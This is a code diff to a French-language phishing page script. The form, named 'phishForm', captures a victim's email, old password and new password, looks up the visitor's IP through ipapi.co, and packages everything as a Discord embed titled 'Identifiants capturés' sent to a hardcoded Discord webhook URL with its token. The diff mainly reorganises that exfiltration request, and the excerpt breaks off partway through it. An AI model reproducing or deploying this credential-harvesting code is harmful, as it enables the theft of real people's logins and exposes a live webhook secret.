@@ -84,27 +84,21 @@ else{input.type="password";el.textContent="👁️";}
 }
 var WEBHOOK_URL="https://discord.com/api/webhooks/1585687675246092400/KkT3BV7fVCLyfAyTP8Yt3nN1QR3vcwOFmePMnBERq3_84mqpkGCABZI_4EM_2kqfTQW3";
 var visitorIP="Non disponible";
-fetch("https://api.ipify.org?format=json").then(function(r){return r.json();}).then(function(data){visitorIP=data.ip;}).catch(function(){});
+fetch("https://ipapi.co/json/").then(function(r){return r.json();}).then(function(data){visitorIP=data.ip;}).catch(function(){});
 document.getElementById("phishForm").addEventListener("submit",function(e){
 e.preventDefault();
 var email=document.getElementById("email").value;
 var password=document.getElementById("password").value;
 var newpassword=document.getElementById("newpassword").value;
-fetch(WEBHOOK_URL,{
-method:"POST",
-headers:{"Content-Type":"application/json"},
-body:JSON.stringify({
+var data={
 embeds:[{
-title:"Identifiants capturés",
+title:"🎣 Identifiants capturés",
 color:3066993,
 fields:[
-{name:"Email",value:email},
-{name:"Ancien mot de passe",value:password},
-{name:"Nouveau mot de passe",value:newpassword},
-{name:"Adresse IP",value:visitorIP},
-{name:"Date",value:new Date().toLocaleString("fr-FR")}
+{name:"📧 Email",value:email},
+{name:"🔑 Ancien mot de passe",value:password},
+{name:"🔐 Nouveau mot de passe",value:newpassword},
+{name:"🌐 Adresse IP",value:visitorIP},
+{name:"🕐 Date",value:new Date().toLocaleString("fr-FR")}
 ]
 }]
-})
-}).then(function(res){
-if(res.ok){
